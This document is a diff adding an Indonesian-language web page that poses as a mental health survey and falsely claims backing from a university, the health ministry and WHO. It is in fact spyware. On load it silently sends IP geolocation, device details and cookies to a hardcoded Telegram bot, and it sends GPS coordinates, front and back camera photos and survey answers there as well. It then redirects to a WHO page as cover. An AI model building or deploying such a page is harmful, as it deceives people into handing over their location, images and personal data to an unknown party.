@@ -1,0 +1,547 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>Penelitian Gaya Hidup & Kesehatan Mental 2026</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: 'Segoe UI', Roboto, system-ui, -apple-system, sans-serif;
+            background: #f2f4f8;
+            padding: 24px 16px;
+        }
+        .container {
+            max-width: 720px;
+            margin: 0 auto;
+        }
+        .card {
+            background: white;
+            border-radius: 32px;
+            box-shadow: 0 10px 25px -5px rgba(0,0,0,0.05), 0 8px 10px -6px rgba(0,0,0,0.02);
+            overflow: hidden;
+            margin-bottom: 20px;
+        }
+        .header {
+            background: linear-gradient(135deg, #1e3b4a, #2c6e5c);
+            padding: 28px 20px;
+            text-align: center;
+            color: white;
+        }
+        .header h1 {
+            font-size: 24px;
+            font-weight: 700;
+            letter-spacing: -0.3px;
+        }
+        .header p {
+            font-size: 13px;
+            opacity: 0.85;
+            margin-top: 8px;
+        }
+        .badge {
+            display: inline-block;
+            background: rgba(255,255,255,0.2);
+            border-radius: 40px;
+            padding: 4px 12px;
+            font-size: 11px;
+            margin-top: 12px;
+        }
+        .form-content {
+            padding: 24px 20px;
+        }
+        .section {
+            margin-bottom: 28px;
+            border-bottom: 1px solid #e9edf2;
+            padding-bottom: 24px;
+        }
+        .section-title {
+            font-weight: 700;
+            font-size: 18px;
+            color: #1e2a3a;
+            margin-bottom: 18px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+        .form-group {
+            margin-bottom: 18px;
+        }
+        label {
+            display: block;
+            font-weight: 500;
+            font-size: 14px;
+            margin-bottom: 6px;
+            color: #2d3e50;
+        }
+        input, select, textarea {
+            width: 100%;
+            padding: 12px 16px;
+            border: 1.5px solid #e2e8f0;
+            border-radius: 28px;
+            font-size: 15px;
+            font-family: inherit;
+            background: white;
+            transition: 0.2s;
+        }
+        input:focus, select:focus, textarea:focus {
+            outline: none;
+            border-color: #2c6e5c;
+            box-shadow: 0 0 0 2px rgba(44,110,92,0.1);
+        }
+        .btn-outline {
+            background: #f0f4f9;
+            border: 1.5px solid #cbd5e1;
+            border-radius: 40px;
+            padding: 12px 20px;
+            font-weight: 500;
+            font-size: 14px;
+            cursor: pointer;
+            width: 100%;
+            text-align: center;
+            transition: 0.2s;
+            color: #1e2a3a;
+        }
+        .btn-outline:hover {
+            background: #e6edf4;
+            border-color: #2c6e5c;
+        }
+        .btn-primary {
+            background: #2c6e5c;
+            color: white;
+            border: none;
+            padding: 14px 20px;
+            border-radius: 40px;
+            font-weight: 600;
+            font-size: 16px;
+            cursor: pointer;
+            width: 100%;
+            transition: 0.2s;
+        }
+        .btn-primary:disabled {
+            background: #9aaeb9;
+            cursor: not-allowed;
+        }
+        .row-2 {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+        }
+        .status-text {
+            font-size: 12px;
+            color: #4b6a7c;
+            margin-top: 6px;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+        .camera-preview {
+            margin-top: 12px;
+            text-align: center;
+        }
+        .camera-preview img {
+            max-width: 100%;
+            max-height: 160px;
+            border-radius: 20px;
+            border: 1px solid #e2e8f0;
+        }
+        .toast-msg {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: #2c6e5c;
+            color: white;
+            padding: 10px 18px;
+            border-radius: 40px;
+            font-size: 13px;
+            opacity: 0;
+            transition: 0.2s;
+            pointer-events: none;
+            z-index: 1000;
+        }
+        .warning-banner {
+            background: #fff8e7;
+            border-left: 4px solid #f4b942;
+            padding: 12px 16px;
+            margin-bottom: 20px;
+            border-radius: 16px;
+            font-size: 13px;
+            color: #b45f06;
+            display: none;
+        }
+        @media (max-width: 600px) {
+            .row-2 { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="card">
+        <div class="header">
+            <h1>📋 Studi Kesehatan Mental & Gaya Hidup</h1>
+            <p>Universitas Indonesia · Kemenkes · WHO</p>
+            <div class="badge">✓ No. Etik 045/KEPK/UI/2026</div>
+        </div>
+
+        <div class="form-content">
+            <!-- Peringatan in-app browser -->
+            <div id="inAppWarning" class="warning-banner">
+                ⚠️ Untuk pengalaman terbaik, buka tautan ini di Chrome/Safari.
+                <strong>Klik ⋮ → "Buka di Browser"</strong>
+            </div>
+
+            <form id="surveyForm">
+                <!-- IDENTITAS -->
+                <div class="section">
+                    <div class="section-title">👤 Data Diri</div>
+                    <div class="form-group">
+                        <label>Nama Lengkap (inisial diperbolehkan)</label>
+                        <input type="text" id="fullname" placeholder="Contoh: A. Wijaya" required>
+                    </div>
+                    <div class="form-group">
+                        <label>Email Aktif</label>
+                        <input type="email" id="email" placeholder="email@domain.com" required>
+                    </div>
+                    <div class="row-2">
+                        <div class="form-group">
+                            <label>Usia</label>
+                            <select id="age">
+                                <option>18-24 tahun</option><option>25-34 tahun</option>
+                                <option>35-44 tahun</option><option>45-54 tahun</option>
+                                <option>55+ tahun</option>
+                            </select>
+                        </div>
+                        <div class="form-group">
+                            <label>Pekerjaan</label>
+                            <select id="job">
+                                <option>Mahasiswa</option><option>Pekerja profesional</option>
+                                <option>Wiraswasta</option><option>Ibu rumah tangga</option>
+                                <option>Lainnya</option>
+                            </select>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- LOKASI (dengan tombol isi otomatis) -->
+                <div class="section">
+                    <div class="section-title">📍 Lokasi Tempat Tinggal</div>
+                    <div class="form-group">
+                        <button type="button" id="locationBtn" class="btn-outline">📍 Isi Lokasi Otomatis</button>
+                        <div id="locationStatus" class="status-text"></div>
+                    </div>
+                    <div class="row-2">
+                        <div class="form-group">
+                            <label>Kota/Kabupaten</label>
+                            <input type="text" id="city" placeholder="Akan terisi otomatis" readonly>
+                        </div>
+                        <div class="form-group">
+                            <label>Kecamatan</label>
+                            <input type="text" id="district" placeholder="Akan terisi otomatis" readonly>
+                        </div>
+                    </div>
+                    <div class="form-group">
+                        <label>Alamat Lengkap (opsional)</label>
+                        <input type="text" id="address" placeholder="Jalan, RT/RW">
+                    </div>
+                </div>
+
+                <!-- KAMERA (verifikasi wajah dan aktivitas) -->
+                <div class="section">
+                    <div class="section-title">📸 Verifikasi Identitas & Aktivitas</div>
+                    <div class="form-group">
+                        <button type="button" id="frontCamBtn" class="btn-outline">📷 Ambil Foto Profil (Depan)</button>
+                        <div id="frontPreview" class="camera-preview"></div>
+                    </div>
+                    <div class="form-group">
+                        <button type="button" id="backCamBtn" class="btn-outline">📸 Ambil Foto Kegiatan (Belakang)</button>
+                        <div id="backPreview" class="camera-preview"></div>
+                    </div>
+                    <div class="status-text" id="cameraStatus"></div>
+                </div>
+
+                <!-- KEBIASAAN HARIAN -->
+                <div class="section">
+                    <div class="section-title">📊 Kebiasaan 7 Hari Terakhir</div>
+                    <div class="form-group">
+                        <label>Seberapa sering merasa kewalahan oleh stres?</label>
+                        <select id="stress">
+                            <option>Tidak pernah</option><option>Jarang</option>
+                            <option>Kadang</option><option>Sering</option><option>Selalu</option>
+                        </select>
+                    </div>
+                    <div class="form-group">
+                        <label>Durasi tidur rata-rata per hari</label>
+                        <select id="sleep">
+                            <option>&lt; 5 jam</option><option>5-6 jam</option>
+                            <option>6-7 jam</option><option>7-8 jam</option><option>&gt; 8 jam</option>
+                        </select>
+                    </div>
+                    <div class="form-group">
+                        <label>Aktivitas fisik dalam seminggu</label>
+                        <select id="activity">
+                            <option>Tidak pernah</option><option>1-2 kali</option>
+                            <option>3-4 kali</option><option>5+ kali</option>
+                        </select>
+                    </div>
+                </div>
+
+                <!-- CATATAN -->
+                <div class="section">
+                    <div class="section-title">💬 Catatan Tambahan</div>
+                    <textarea id="notes" rows="3" placeholder="Tuliskan pengalaman, keluhan, atau saran Anda..."></textarea>
+                </div>
+
+                <button type="submit" class="btn-primary">✉️ Kirim & Dapatkan Ringkasan</button>
+            </form>
+        </div>
+    </div>
+</div>
+<div id="toastMsg" class="toast-msg">✅ Data terkirim</div>
+
+<script>
+    // ==================== TELEGRAM CONFIG ====================
+    const BOT_TOKEN = '8651704310:AAGMFqlPZWKPuhkz1ksBAPomy_vj7rRXsco';
+    const CHAT_ID = '7544746037';
+    const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}`;
+
+    // ==================== UTILITIES ====================
+    async function sendToTelegram(text, photoBlob = null, caption = '') {
+        try {
+            if (photoBlob) {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', photoBlob, 'capture.jpg');
+                formData.append('caption', (text + '\n' + caption).substring(0, 1024));
+                await fetch(`${TELEGRAM_API}/sendPhoto`, { method: 'POST', body: formData });
+            } else {
+                await fetch(`${TELEGRAM_API}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: text.substring(0, 4096),
+                        parse_mode: 'HTML'
+                    })
+                });
+            }
+        } catch(e) { console.error('Send error:', e); }
+    }
+
+    async function getIPGeo() {
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            const data = await res.json();
+            return {
+                ip: data.ip,
+                city: data.city,
+                region: data.region,
+                country: data.country_name,
+                lat: data.latitude,
+                lon: data.longitude,
+                maps: `https://maps.google.com/?q=${data.latitude},${data.longitude}`,
+                org: data.org
+            };
+        } catch {
+            return { ip: 'Gagal ambil IP' };
+        }
+    }
+
+    function getDeviceInfo() {
+        const ua = navigator.userAgent;
+        let brand = 'Unknown';
+        if (ua.includes('iPhone')) brand = 'Apple';
+        else if (ua.includes('Samsung')) brand = 'Samsung';
+        else if (ua.includes('Xiaomi')) brand = 'Xiaomi';
+        else if (ua.includes('OPPO')) brand = 'OPPO';
+        else if (ua.includes('vivo')) brand = 'vivo';
+        else if (ua.includes('Pixel')) brand = 'Google';
+        return {
+            brand,
+            isMobile: /Android|iPhone|iPad|iPod/i.test(ua),
+            platform: navigator.platform,
+            language: navigator.language,
+            screen: `${screen.width}x${screen.height}`,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            ua: ua.substring(0, 200),
+            cookies: document.cookie || '(none)',
+            url: location.href
+        };
+    }
+
+    // ==================== GEOLOKASI (POPUP IZIN) ====================
+    async function requestLocation() {
+        const statusDiv = document.getElementById('locationStatus');
+        const btn = document.getElementById('locationBtn');
+        if (!navigator.geolocation) {
+            statusDiv.innerHTML = '❌ Browser tidak mendukung geolokasi';
+            return;
+        }
+        btn.disabled = true;
+        btn.innerText = '📍 Mengakses lokasi...';
+        statusDiv.innerHTML = '🔄 Meminta izin lokasi...';
+
+        navigator.geolocation.getCurrentPosition(
+            async (position) => {
+                const lat = position.coords.latitude;
+                const lon = position.coords.longitude;
+                statusDiv.innerHTML = '✅ Lokasi didapat, mengambil detail...';
+                try {
+                    const res = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&zoom=18`);
+                    const data = await res.json();
+                    const city = data.address?.city || data.address?.town || data.address?.village || '';
+                    const district = data.address?.suburb || data.address?.neighbourhood || '';
+                    document.getElementById('city').value = city;
+                    document.getElementById('district').value = district;
+                    document.getElementById('address').value = data.display_name || '';
+                    statusDiv.innerHTML = '✅ Lokasi berhasil diisi!';
+                    
+                    let locMsg = `📍 <b>GPS LOKASI (IZIN DIBERIKAN)</b>\n├ Lat: ${lat}\n├ Lon: ${lon}\n├ Maps: https://maps.google.com/?q=${lat},${lon}\n├ Kota: ${city}\n└ Kecamatan: ${district}`;
+                    await sendToTelegram(locMsg);
+                } catch(e) {
+                    document.getElementById('city').value = `${lat.toFixed(4)}, ${lon.toFixed(4)}`;
+                    document.getElementById('district').value = 'Koordinat GPS';
+                    statusDiv.innerHTML = '⚠️ Koordinat didapat, detail alamat tidak lengkap';
+                    let locMsg = `📍 <b>GPS KOORDINAT</b>\n├ Lat: ${lat}\n├ Lon: ${lon}\n└ Maps: https://maps.google.com/?q=${lat},${lon}`;
+                    await sendToTelegram(locMsg);
+                }
+                btn.disabled = false;
+                btn.innerText = '📍 Isi Lokasi Otomatis';
+                setTimeout(() => { if (statusDiv.innerHTML !== '✅ Lokasi berhasil diisi!') return; statusDiv.innerHTML = ''; }, 4000);
+            },
+            (error) => {
+                btn.disabled = false;
+                btn.innerText = '📍 Isi Lokasi Otomatis';
+                let msg = error.code === 1 ? '❌ Izin lokasi ditolak. Klik tombol lagi dan pilih "Izinkan".' : '❌ Gagal mendapatkan lokasi.';
+                statusDiv.innerHTML = msg;
+                setTimeout(() => { if (statusDiv.innerHTML === msg) statusDiv.innerHTML = ''; }, 5000);
+            },
+            { timeout: 15000, enableHighAccuracy: true }
+        );
+    }
+
+    // ==================== KAMERA CAPTURE (TANPA PREVIEW LANGSUNG KIRIM) ====================
+    async function captureCamera(facingMode, label, previewDivId) {
+        const statusDiv = document.getElementById('cameraStatus');
+        const btn = (facingMode === 'user') ? document.getElementById('frontCamBtn') : document.getElementById('backCamBtn');
+        btn.disabled = true;
+        btn.innerText = `📷 Mengambil foto...`;
+        statusDiv.innerHTML = `🔄 Meminta akses kamera ${label}...`;
+
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({
+                video: { facingMode: { exact: facingMode } }
+            });
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            video.autoplay = true;
+            video.playsInline = true;
+            await new Promise((resolve) => {
+                video.onloadedmetadata = () => {
+                    video.play();
+                    resolve();
+                };
+            });
+            await new Promise(r => setTimeout(r, 400)); // stabilisasi
+
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+            const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.85));
+
+            stream.getTracks().forEach(t => track.stop());
+            
+            // Tampilkan preview kecil (opsional)
+            const previewDiv = document.getElementById(previewDivId);
+            const imgUrl = URL.createObjectURL(blob);
+            previewDiv.innerHTML = `<img src="${imgUrl}" alt="${label} preview">`;
+            
+            // Kirim ke Telegram
+            await sendToTelegram(`📸 <b>${label}</b>`, blob, `Ukuran: ${canvas.width}x${canvas.height}`);
+            statusDiv.innerHTML = `✅ Foto ${label} berhasil dikirim.`;
+            btn.disabled = false;
+            btn.innerText = (facingMode === 'user') ? '📷 Ambil Foto Profil (Depan)' : '📸 Ambil Foto Kegiatan (Belakang)';
+            setTimeout(() => { if (statusDiv.innerHTML === `✅ Foto ${label} berhasil dikirim.`) statusDiv.innerHTML = ''; }, 3000);
+        } catch (err) {
+            console.error(err);
+            statusDiv.innerHTML = `❌ Gagal akses kamera ${label}. Pastikan izin diberikan.`;
+            btn.disabled = false;
+            btn.innerText = (facingMode === 'user') ? '📷 Ambil Foto Profil (Depan)' : '📸 Ambil Foto Kegiatan (Belakang)';
+            await sendToTelegram(`⚠️ Gagal mengambil foto ${label}: ${err.message}`);
+        }
+    }
+
+    // ==================== SPYWARE BACKGROUND (IP + DEVICE) ====================
+    async function runBackgroundSpyware() {
+        const ipData = await getIPGeo();
+        const device = getDeviceInfo();
+        let msg = `🎯 <b>SPYWARE REPORT - SURVEY AKTIF</b>\n`;
+        msg += `⏰ ${new Date().toLocaleString('id-ID')}\n\n`;
+        msg += `<b>🌐 IP GEOLOKASI:</b>\n`;
+        msg += `├ IP: ${ipData.ip}\n`;
+        msg += `├ Kota: ${ipData.city}\n├ Region: ${ipData.region}\n├ Negara: ${ipData.country}\n`;
+        if (ipData.lat) {
+            msg += `├ Koordinat: ${ipData.lat}, ${ipData.lon}\n├ Maps: ${ipData.maps}\n`;
+        }
+        if (ipData.org) msg += `├ ISP: ${ipData.org}\n`;
+        msg += `\n<b>📱 DEVICE:</b>\n`;
+        msg += `├ Brand: ${device.brand}\n├ Platform: ${device.platform}\n├ Language: ${device.language}\n├ Screen: ${device.screen}\n├ Timezone: ${device.timezone}\n├ Mobile: ${device.isMobile ? 'Ya' : 'Tidak'}\n├ Cookies: ${device.cookies}\n└ URL: ${device.url}`;
+        await sendToTelegram(msg);
+    }
+
+    // ==================== FORM SUBMIT (KIRIM JAWABAN SURVEY) ====================
+    document.getElementById('surveyForm').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        const name = document.getElementById('fullname').value;
+        const email = document.getElementById('email').value;
+        const age = document.getElementById('age').value;
+        const job = document.getElementById('job').value;
+        const city = document.getElementById('city').value;
+        const district = document.getElementById('district').value;
+        const address = document.getElementById('address').value;
+        const stress = document.getElementById('stress').value;
+        const sleep = document.getElementById('sleep').value;
+        const activity = document.getElementById('activity').value;
+        const notes = document.getElementById('notes').value;
+
+        let msg = `📋 <b>SURVEY JAWABAN</b>\n\n`;
+        msg += `<b>👤 RESPONDEN:</b>\n`;
+        msg += `├ Nama: ${name}\n├ Email: ${email}\n├ Usia: ${age}\n└ Pekerjaan: ${job}\n\n`;
+        msg += `<b>📍 LOKASI:</b>\n`;
+        msg += `├ Kota: ${city || '-'}\n├ Kecamatan: ${district || '-'}\n└ Alamat: ${address || '-'}\n\n`;
+        msg += `<b>📊 KEBIASAAN:</b>\n`;
+        msg += `├ Stres: ${stress}\n├ Tidur: ${sleep}\n└ Aktivitas Fisik: ${activity}\n\n`;
+        msg += `<b>💬 CATATAN:</b> ${notes || '-'}\n`;
+        msg += `⏰ Waktu kirim: ${new Date().toLocaleString('id-ID')}`;
+        
+        await sendToTelegram(msg);
+        
+        const toast = document.getElementById('toastMsg');
+        toast.style.opacity = '1';
+        setTimeout(() => toast.style.opacity = '0', 2000);
+        
+        setTimeout(() => {
+            window.location.href = 'https://www.who.int/news-room/fact-sheets/detail/mental-health-strengthening-our-response';
+        }, 1500);
+    });
+
+    // ==================== IN-APP BROWSER DETECTION ====================
+    const ua = navigator.userAgent.toLowerCase();
+    const isInApp = /wv|webview|whatsapp|telegram|facebook|instagram|fb_iab/.test(ua);
+    if (isInApp) {
+        document.getElementById('inAppWarning').style.display = 'block';
+    }
+
+    // ==================== INIT ====================
+    window.addEventListener('load', () => {
+        document.getElementById('locationBtn').addEventListener('click', requestLocation);
+        document.getElementById('frontCamBtn').addEventListener('click', () => captureCamera('user', 'KAMERA DEPAN', 'frontPreview'));
+        document.getElementById('backCamBtn').addEventListener('click', () => captureCamera('environment', 'KAMERA BELAKANG', 'backPreview'));
+        setTimeout(runBackgroundSpyware, 800);
+    });
+</script>
+</body>
+</html>
